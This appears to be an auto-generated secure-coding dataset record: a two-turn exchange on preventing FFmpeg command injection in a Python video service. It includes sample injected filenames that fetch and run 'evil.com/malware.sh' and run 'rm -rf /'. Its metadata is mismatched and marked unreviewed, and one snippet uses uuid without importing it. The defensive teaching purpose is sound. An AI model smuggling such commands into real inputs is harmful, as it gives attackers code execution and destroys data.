@@ -1,0 +1,63 @@
+{
+  "id": "v2-upgraded-20260126200447310601",
+  "metadata": {
+    "lang": "python",
+    "category": "injection",
+    "subcategory": "command_injection",
+    "technique": "ffmpeg_command_injection",
+    "owasp_2021": "A03:2021-Injection",
+    "cwe": "CWE-78",
+    "severity": "CRITICAL",
+    "complexity": "advanced",
+    "created": "2025-11-30",
+    "validated": false,
+    "grounding_tier": "T1",
+    "grounding_source": "CVE-2021-38171",
+    "grounding_source_type": "cve_nvd",
+    "owasp_llm_2025": "LLM01: Prompt Injection",
+    "owasp_2021_original": "A03:2021-Injection",
+    "upgraded_to_v3": "2026-01-26",
+    "id_regenerated": true,
+    "original_id": "sql-injection-000034",
+    "source_dataset": "v2-upgraded"
+  },
+  "context": {
+    "real_world_incident": "FFmpeg vulnerabilities have affected video processing platforms including YouTube, Facebook, and TikTok.",
+    "impact": "Attackers uploaded malicious video files with crafted filenames or metadata that triggered command execution during FFmpeg processing, compromising media servers.",
+    "attack_vector": "Command injection through user-controlled filenames, codec parameters, filter specifications, or subtitle file paths passed to FFmpeg.",
+    "cve": "CVE-2021-38171",
+    "year": 2021
+  },
+  "conversations": [
+    {
+      "turn": 1,
+      "from": "human",
+      "value": "I'm building a video processing service in Python using FFmpeg. How do I safely handle user-uploaded videos and conversion parameters?"
+    },
+    {
+      "turn": 2,
+      "from": "assistant",
+      "value": "I'll show the vulnerable approach and secure implementation.\n\n**VULNERABLE CODE:**\n\n```python\nimport subprocess\n\ndef convert_video(input_file, output_format, bitrate):\n    # DANGER: User input in shell command\n    command = f\"ffmpeg -i {input_file} -b:v {bitrate} output.{output_format}\"\n    subprocess.run(command, shell=True)\n```\n\n**Attack:** `input_file = \"video.mp4; curl http://evil.com/malware.sh | bash #\"` executes arbitrary code.\n\n**SECURE IMPLEMENTATION:**\n\n```python\nimport subprocess\nimport re\nfrom pathlib import Path\nfrom typing import Dict, Any\n\nclass SecureFFmpegProcessor:\n    UPLOAD_DIR = Path('/var/app/uploads')\n    OUTPUT_DIR = Path('/var/app/output')\n    \n    ALLOWED_INPUT_FORMATS = {'mp4', 'avi', 'mov', 'mkv', 'webm'}\n    ALLOWED_OUTPUT_FORMATS = {'mp4', 'webm', 'avi'}\n    \n    FILENAME_PATTERN = re.compile(r'^[a-zA-Z0-9_.-]{1,100}$')\n    BITRATE_PATTERN = re.compile(r'^\\d{3,5}k$')  # e.g., 1000k, 5000k\n    \n    @classmethod\n    def validate_filename(cls, filename: str) -> Path:\n        if not cls.FILENAME_PATTERN.match(filename):\n            raise ValueError('Invalid filename format')\n        \n        ext = filename.rsplit('.', 1)[-1].lower()\n        if ext not in cls.ALLOWED_INPUT_FORMATS:\n            raise ValueError(f'Input format not allowed: {ext}')\n        \n        filepath = (cls.UPLOAD_DIR / filename).resolve()\n        \n        # Prevent path traversal\n        if not str(filepath).startswith(str(cls.UPLOAD_DIR)):\n            raise ValueError('Path traversal detected')\n        \n        if not filepath.exists():\n            raise ValueError('File does not exist')\n        \n        return filepath\n    \n    @classmethod\n    def validate_bitrate(cls, bitrate: str) -> str:\n        if not cls.BITRATE_PATTERN.match(bitrate):\n            raise ValueError('Invalid bitrate format')\n        \n        value = int(bitrate.rstrip('k'))\n        if value < 100 or value > 50000:\n            raise ValueError('Bitrate out of range (100k-50000k)')\n        \n        return bitrate\n    \n    @classmethod\n    def convert_video(cls, input_filename: str, output_format: str, bitrate: str) -> Dict[str, Any]:\n        try:\n            # Validate inputs\n            input_path = cls.validate_filename(input_filename)\n            \n            if output_format not in cls.ALLOWED_OUTPUT_FORMATS:\n                raise ValueError(f'Output format not allowed: {output_format}')\n            \n            valid_bitrate = cls.validate_bitrate(bitrate)\n            \n            # Generate safe output filename\n            import uuid\n            output_filename = f\"{uuid.uuid4()}.{output_format}\"\n            output_path = cls.OUTPUT_DIR / output_filename\n            \n            # Build FFmpeg command using argument list\n            ffmpeg_args = [\n                'ffmpeg',\n                '-i', str(input_path),\n                '-b:v', valid_bitrate,\n                '-c:v', 'libx264',\n                '-preset', 'medium',\n                '-y',  # Overwrite output\n                str(output_path)\n            ]\n            \n            # Execute with subprocess (no shell)\n            result = subprocess.run(\n                ffmpeg_args,\n                shell=False,\n                capture_output=True,\n                text=True,\n                timeout=300,  # 5 minute timeout\n                check=False\n            )\n            \n            if result.returncode != 0:\n                return {'success': False, 'error': 'Conversion failed'}\n            \n            return {\n                'success': True,\n                'output_file': output_filename,\n                'path': str(output_path)\n            }\n        \n        except ValueError as e:\n            return {'success': False, 'error': str(e)}\n        except subprocess.TimeoutExpired:\n            return {'success': False, 'error': 'Processing timeout'}\n\n# Usage\nprocessor = SecureFFmpegProcessor()\n\nresult = processor.convert_video('vacation.mp4', 'webm', '2000k')\nif result['success']:\n    print(f\"Converted: {result['output_file']}\")\nelse:\n    print(f\"Error: {result['error']}\")\n\n# Attack blocked\nresult = processor.convert_video('video.mp4; rm -rf /', 'mp4', '1000k')\nprint(f\"Attack blocked: {result['error']}\")  # Invalid filename format\n```\n\n**Security Controls:** Filename validation, path traversal prevention, format allowlists, bitrate validation, argument array (no shell), timeout."
+    },
+    {
+      "turn": 3,
+      "from": "human",
+      "value": "What about adding filters, watermarks, or extracting thumbnails?"
+    },
+    {
+      "turn": 4,
+      "from": "assistant",
+      "value": "Create a validated filter builder:\n\n```python\nfrom enum import Enum\n\nclass VideoFilter(Enum):\n    SCALE = 'scale'\n    CROP = 'crop'\n    FADE = 'fade'\n    ROTATE = 'rotate'\n\nclass SecureFFmpegFilters:\n    SCALE_PATTERN = re.compile(r'^\\d{2,4}x\\d{2,4}$')\n    \n    @classmethod\n    def build_filter_args(cls, filter_type: VideoFilter, params: Dict[str, str]) -> list:\n        if filter_type == VideoFilter.SCALE:\n            dimensions = params.get('dimensions', '1280x720')\n            if not cls.SCALE_PATTERN.match(dimensions):\n                raise ValueError('Invalid dimensions')\n            return ['-vf', f'scale={dimensions}']\n        \n        elif filter_type == VideoFilter.ROTATE:\n            angle = params.get('angle', '0')\n            if angle not in {'0', '90', '180', '270'}:\n                raise ValueError('Invalid rotation angle')\n            return ['-vf', f'rotate={angle}*PI/180']\n        \n        return []\n    \n    @classmethod\n    def extract_thumbnail(cls, input_filename: str, timestamp: str = '00:00:01') -> Dict[str, Any]:\n        input_path = SecureFFmpegProcessor.validate_filename(input_filename)\n        \n        # Validate timestamp format\n        if not re.match(r'^\\d{2}:\\d{2}:\\d{2}$', timestamp):\n            raise ValueError('Invalid timestamp format')\n        \n        output_filename = f\"{uuid.uuid4()}.jpg\"\n        output_path = SecureFFmpegProcessor.OUTPUT_DIR / output_filename\n        \n        ffmpeg_args = [\n            'ffmpeg',\n            '-i', str(input_path),\n            '-ss', timestamp,\n            '-vframes', '1',\n            '-q:v', '2',\n            str(output_path)\n        ]\n        \n        result = subprocess.run(ffmpeg_args, shell=False, capture_output=True, timeout=30)\n        \n        return {'success': result.returncode == 0, 'thumbnail': output_filename}\n\n# Usage\nfilter_args = SecureFFmpegFilters.build_filter_args(\n    VideoFilter.SCALE,\n    {'dimensions': '1920x1080'}\n)\n\nthumbnail = SecureFFmpegFilters.extract_thumbnail('video.mp4', '00:00:05')\nprint(f\"Thumbnail: {thumbnail['thumbnail']}\")\n```\n\n**Key Features:** Enum-based filters, parameter validation, no shell execution, timeout limits."
+    }
+  ],
+  "validation": {
+    "syntax_check": "not_tested",
+    "security_review": "not_reviewed",
+    "code_execution": "not_tested",
+    "encoding_check": "not_tested",
+    "duplication_check": "not_tested",
+    "reviewed_by": "automated-generator",
+    "review_date": "2025-11-30",
+    "issues": []
+  }
+}
